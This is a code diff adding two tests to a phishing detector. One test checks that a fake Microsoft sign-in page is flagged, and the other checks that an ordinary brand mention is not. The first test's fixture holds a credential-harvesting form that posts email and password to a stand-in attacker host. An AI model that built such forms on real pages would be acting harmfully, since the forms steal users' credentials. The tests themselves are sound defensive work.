@@ -157,3 +157,52 @@ def test_unavailable_page_inspection_does_not_erase_dns_or_tls_evidence(
     )
     assert result["status"] == "no_obvious_threat"
     assert result["risk_level"] == "low"
+
+
+def test_brand_claim_and_external_credential_collection_are_combined(
+    monkeypatch, successful_network_checks
+):
+    """A protected brand claim plus an external password form is strong evidence."""
+    html = """
+    <title>Microsoft account sign in</title>
+    <h1>Sign in to Microsoft</h1>
+    <form action="https://collector.attacker.test/receive" method="post">
+      <input type="email" name="email">
+      <input type="password" name="password">
+    </form>
+    """
+    monkeypatch.setattr(
+        static_page_security,
+        "fetch_public_html",
+        lambda url: _fetch_result(html),
+    )
+
+    result = phishing.detect_phishing("https://example.com/")
+
+    categories = {item["category"] for item in result["findings"]}
+    assert "brand_impersonation" in categories
+    assert "credential_form" in categories
+    assert result["risk_level"] == "high"
+
+
+def test_ordinary_brand_reference_does_not_create_impersonation_finding(
+    monkeypatch, successful_network_checks
+):
+    """A brand mentioned in ordinary page copy is not treated as a fake login."""
+    html = """
+    <title>Online shopping guide</title>
+    <h1>Ways to pay online</h1>
+    <p>Some stores accept PayPal as a payment option.</p>
+    """
+    monkeypatch.setattr(
+        static_page_security,
+        "fetch_public_html",
+        lambda url: _fetch_result(html),
+    )
+
+    result = phishing.detect_phishing("https://example.com/")
+
+    assert not any(
+        item["category"] == "brand_impersonation"
+        for item in result["findings"]
+    )
